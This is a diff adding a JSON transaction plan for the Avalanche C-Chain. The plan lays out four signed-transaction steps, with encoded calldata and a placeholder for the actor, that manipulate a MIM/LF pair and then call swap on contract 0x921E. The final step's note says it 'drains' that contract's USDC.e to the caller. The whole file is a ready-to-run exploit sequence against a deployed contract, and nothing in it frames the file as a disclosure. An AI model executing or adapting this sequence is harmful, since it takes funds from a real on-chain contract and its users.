@@ -1,0 +1,61 @@
+{
+ "chain": "Avalanche C-Chain",
+ "chain_id": 43114,
+ "pinned_block": 104005344,
+ "pinned_block_hash": "0xbdcb3bc73e3400e0d149659bb9e31774ffbc2e7e179b369e401b91c11f4459dd",
+ "status": "NO-GO template; 4 sequential EOA txs, valid only while 0x921E holds 195145 USDC.e and RFV=558. Replace actor placeholder in tx2 with your address (script computes live values).",
+ "txs": [
+  {
+   "step": 1,
+   "from": "$PRIVATE_KEY",
+   "to": "0x130966628846BFd36ff31a822705796e8cb8C18D",
+   "value_wei": "0",
+   "data": "0xa9059cbb000000000000000000000000d7cdc2e47ab29a6b651704e39374bb9857f02e02000000000000000000000000000000000000000000000000000a33bcb01121a1",
+   "signature": "transfer(address,uint256)",
+   "args": {
+    "recipient": "0xd7cDC2e47aB29a6b651704e39374Bb9857F02e02",
+    "amount_wei": "2871635267887521"
+   },
+   "note": "Move MIM into the MIM/LF pair before pair.swap; requires MIM balance on actor."
+  },
+  {
+   "step": 2,
+   "from": "$PRIVATE_KEY",
+   "to": "0xd7cDC2e47aB29a6b651704e39374Bb9857F02e02",
+   "value_wei": "0",
+   "data": "0x022c0d9f0000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000215a2f1000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000800000000000000000000000000000000000000000000000000000000000000000",
+   "signature": "swap(uint256,uint256,address,bytes)",
+   "args": {
+    "amount0Out": "0",
+    "amount1Out": "34972401",
+    "to": "REPLACE_WITH_ACTOR",
+    "data": "0x"
+   },
+   "note": "Receive 34,972,401 raw LF (0.034972401 LF)."
+  },
+  {
+   "step": 3,
+   "from": "$PRIVATE_KEY",
+   "to": "0x5684a087C739A2e845F4AaAaBf4FBd261edc2bE8",
+   "value_wei": "0",
+   "data": "0x095ea7b3000000000000000000000000921e40dbfda4b3c7339f6f7d197e2c021160ec8b000000000000000000000000000000000000000000000000000000000215a2f1",
+   "signature": "approve(address,uint256)",
+   "args": {
+    "spender": "0x921E40DbFdA4B3C7339f6F7D197e2C021160eC8b",
+    "amount": "34972401"
+   }
+  },
+  {
+   "step": 4,
+   "from": "$PRIVATE_KEY",
+   "to": "0x921E40DbFdA4B3C7339f6F7D197e2C021160eC8b",
+   "value_wei": "0",
+   "data": "0x94b918de000000000000000000000000000000000000000000000000000000000215a2f1",
+   "signature": "swap(uint256)",
+   "args": {
+    "amount": "34972401"
+   },
+   "note": "Drains 195,145 raw USDC.e (0.195145 USDC.e) to caller."
+  }
+ ]
+}
